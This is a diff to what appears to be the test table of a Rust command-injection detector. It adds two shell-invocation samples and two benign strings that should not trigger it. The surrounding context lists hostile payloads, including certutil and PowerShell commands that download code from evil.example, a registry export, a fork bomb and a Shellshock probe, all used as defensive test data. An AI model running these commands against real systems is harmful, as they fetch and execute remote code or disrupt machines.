@@ -52,6 +52,9 @@ const ATTACKS: &[(&str, &str)] = &[
     ("cmdi", "x& certutil -urlcache -f http://evil.example/p.exe"),
     ("cmdi", ";iex (iwr http://evil.example/x.ps1)"),
     ("cmdi", "a.jpg&regedit /e c:\\out.reg hkey_current_user"),
+    // one-letter classes, `env` running a shell
+    ("cmdi", "/bi[n]/bash -c id"),
+    ("cmdi", "env -i sh -c id"),
     // a fork bomb, Shellshock
     ("cmdi", ":(){ :|:& };:"),
     ("cmdi", "() { :; }; echo vulnerable"),
@@ -275,8 +278,10 @@ const BENIGN: &[&str] = &[
     // Windows tools named in prose, links after a separator
     "use certutil to check a certificate; it ships with Windows",
     "great post; read https://example.com/post for more",
-    // clauses that start with command words
+    // clauses that start with command words, task lists, `env` in prose
     "cat and dog; echo of the past | more",
+    "- [x] cat food\n- [ ] dog food",
+    "env variables are set in .env",
     // recursive code and arrow functions
     "function fib(){ return fib(n-1) + fib(n-2) }",
     "const f = () => { return 1 }",
